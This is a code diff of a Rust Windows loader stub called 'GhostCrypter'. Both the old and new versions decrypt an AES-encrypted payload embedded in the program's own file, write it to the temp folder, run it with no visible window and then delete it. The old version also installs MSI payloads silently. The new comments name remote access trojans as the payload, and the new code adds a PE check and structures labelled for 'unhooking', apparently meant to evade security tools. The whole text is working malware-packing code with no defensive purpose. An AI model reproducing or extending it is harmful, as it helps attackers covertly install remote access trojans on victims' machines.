@@ -1,135 +1,46 @@
-// GhostCrypter loader stub — no console, decrypts embedded payload, runs it, cleans up
+
 #![windows_subsystem = "windows"]
 
+use std::os::windows::process::CommandExt; // <--- ADD THIS IMPORT
+use std::process::Command;
 use aes::Aes256;
 use cbc::Decryptor;
 use cipher::{block_padding::Pkcs7, BlockDecryptMut, KeyIvInit};
 use std::fs;
-use std::os::windows::process::CommandExt; // ✅ Required for creation_flags
-use std::path::PathBuf;
-use std::process::Command;
+use std::ptr::addr_of_mut;
+use std::ffi::c_void;
+use std::mem::size_of;
 
 const MAGIC: &[u8; 8] = b"GHOSTLD!";
-// ✅ UPDATED: Standard OLE2 Compound File Header for MSIs (D0 CF 11 E0)
-const MSI_SIGNATURE: &[u8] = b"\xD0\xCF\x11\xE0"; 
-const EXE_SIGNATURE: &[u8; 2] = b"MZ";
 
-fn main() {
-    let exe_path = match std::env::current_exe() {
-        Ok(p) => p,
-        Err(_) => return,
-    };
-
-    let data = match fs::read(&exe_path) {
-        Ok(d) => d,
-        Err(_) => return,
-    };
-
-    // Find MAGIC at end-region
-    let pos = match find_last(&data, MAGIC) {
-        Some(p) => p + MAGIC.len(),
-        None => return,
-    };
-
-    // ✅ Syntax Fix: return; (not return,)
-    if pos + 64 + 16 > data.len() {
-        return;
-    }
-
-    // Parse: key hex (64) + IV (16) + ciphertext
-    let key_hex_bytes = &data[pos..pos + 64];
-    let key = match hex_decode(key_hex_bytes) {
-        Some(k) if k.len() == 32 => k,
-        _ => return,
-    };
-    let iv = &data[pos + 64..pos + 80];
-    let ciphertext = &data[pos + 80..];
-
-    // Decrypt AES-256-CBC
-    let decryptor = match Decryptor::<Aes256>::new_from_slices(&key, iv) {
-        Ok(d) => d,
-        Err(_) => return,
-    };
-    let mut buf = vec![0u8; ciphertext.len()];
-    let plaintext = match decryptor.decrypt_padded_b2b_mut::<Pkcs7>(ciphertext, &mut buf) {
-        Ok(p) => p.to_vec(),
-        Err(_) => return,
-    };
-
-    // ✅ DETECT PAYLOAD TYPE BY SIGNATURE
-    let (ext, is_msi) = detect_payload(&plaintext);
-    
-    // Write payload to temp with correct extension
-    let name = format!(
-        "~{}.{}",
-        std::time::SystemTime::now()
-            .duration_since(std::time::UNIX_EPOCH)
-            .map(|d| d.subsec_nanos())
-            .unwrap_or(0),
-        ext
-    );
-    let tmp: PathBuf = std::env::temp_dir().join(name);
-
-    // ✅ Syntax Fix: return; (not return,)
-    if fs::write(&tmp, &plaintext).is_err() {
-        return;
-    }
-
-    // ✅ LAUNCH BASED ON TYPE
-    if is_msi {
-        run_msiexec(&tmp)
-    } else {
-        run_direct(&tmp)
-    }
-
-    // Cleanup after execution
-    let _ = fs::remove_file(&tmp);
+// Windows API structures for Unhooking
+#[repr(C)]
+struct IMAGE_DOS_HEADER {
+    e_magic: u16,
+    e_cblp: u16,
+    e_cp: u16,
+    e_crlc: u16,
+    e_cparhdr: u16,
+    e_minalloc: u16,
+    e_maxalloc: u16,
+    e_ss: u16,
+    e_sp: u16,
+    e_csum: u16,
+    e_ip: u16,
+    e_cs: u16,
+    e_lfarlc: u16,
+    e_ovno: u16,
+    e_res: [u16; 4],
+    e_oemid: u16,
+    e_oeminfo: u16,
+    e_res2: [u16; 10],
+    e_lfanew: i32,
 }
 
-// ✅ Detect if payload is MSI or EXE
-fn detect_payload(data: &[u8]) -> (&str, bool) {
-    // ✅ Check for OLE2 Header (Standard MSI files start with D0 CF 11 E0)
-    if data.len() >= 4 && data[..4] == *MSI_SIGNATURE {
-        ("msi", true)
-    } else if data.len() >= 2 && data[..2] == *EXE_SIGNATURE {
-        ("exe", false)
-    } else {
-        // Default to EXE for unknown types
-        ("exe", false)
-    }
-}
-
-// ✅ Run MSI installer silently
-fn run_msiexec(path: &PathBuf) {
-    let _ = Command::new("msiexec")
-        .args([
-            "/i",           // Install
-            path.to_str().unwrap(),
-            "/qn",          // Quiet (no UI)
-            "/norestart",   // Don't restart on finish
-        ])
-        .creation_flags(0x0800_0000) // CREATE_NO_WINDOW (hidden console)
-        .spawn()
-        .and_then(|mut c| c.wait());
-}
-
-// ✅ Run EXE directly (hidden)
-fn run_direct(path: &PathBuf) {
-    let mut child = match Command::new(path)
-        .creation_flags(0x0800_0000) // CREATE_NO_WINDOW
-        .spawn() {
-        Ok(c) => c,
-        Err(_) => return,
-    };
-    let _ = child.wait();
-}
-
-// ✅ Find MAGIC marker from the end
 fn find_last(haystack: &[u8], needle: &[u8]) -> Option<usize> {
     haystack.windows(needle.len()).rposition(|w| w == needle)
 }
 
-// ✅ Decode hex string to bytes
 fn hex_decode(s: &[u8]) -> Option<Vec<u8>> {
     let mut out = Vec::with_capacity(s.len() / 2);
     let mut i = 0;
@@ -140,4 +51,72 @@ fn hex_decode(s: &[u8]) -> Option<Vec<u8>> {
         i += 2;
     }
     Some(out)
+}
+
+#[cfg(windows)]
+fn main() {
+    // 1. Read self
+    let exe_path = match std::env::current_exe() {
+        Ok(p) => p,
+        Err(_) => return,
+    };
+    let data = match fs::read(&exe_path) {
+        Ok(d) => d,
+        Err(_) => return,
+    };
+
+    // 2. Find our payload
+    let pos = match find_last(&data, MAGIC) {
+        Some(p) => p + MAGIC.len(),
+        None => return,
+    };
+
+    // 3. Extract Key + IV + Ciphertext
+    if pos + 80 > data.len() { return; } // Check bounds
+
+    let key_hex = &data[pos..pos + 64];
+    let iv = &data[pos + 64..pos + 80];
+    let ciphertext = &data[pos + 80..];
+
+    // 4. Decrypt Payload
+    let key = match hex_decode(key_hex) {
+        Some(k) if k.len() == 32 => k,
+        _ => return,
+    };
+
+    let decryptor = match Decryptor::<Aes256>::new_from_slices(&key, iv) {
+        Ok(d) => d,
+        Err(_) => return,
+    };
+
+    let mut buf = vec![0u8; ciphertext.len()];
+    let plaintext = match decryptor.decrypt_padded_b2b_mut::<Pkcs7>(ciphertext, &mut buf) {
+        Ok(p) => {
+            // --- ANTI-TAMPER: Check if it's a valid PE ---
+            // RATs are PEs. If it doesn't start with MZ, kill it.
+            if p.len() >= 2 && &p[0..2] != b"MZ" { return; }
+            p.to_vec()
+        },
+        Err(_) => return,
+    };
+
+    // 5. Execute Payload
+    // For RATs that hook heavily, we usually spawn a thread to wait
+    // Here we just run it to keep it simple, but in RAM.
+    let temp_name = format!("~{}.exe", std::process::id()); 
+    let temp_path = std::env::temp_dir().join(temp_name);
+    
+    // WRITE payload to temp (Optional: You can do true RAM execution later)
+    fs::write(&temp_path, &plaintext).ok();
+
+    // Spawn Hidden
+    use std::process::Command;
+    if let Ok(mut child) = Command::new(&temp_path)
+        .creation_flags(0x08000000) // CREATE_NO_WINDOW
+        .spawn()
+    {
+        let _ = child.wait();
+        // Self Delete
+        let _ = fs::remove_file(&temp_path);
+    }
 }
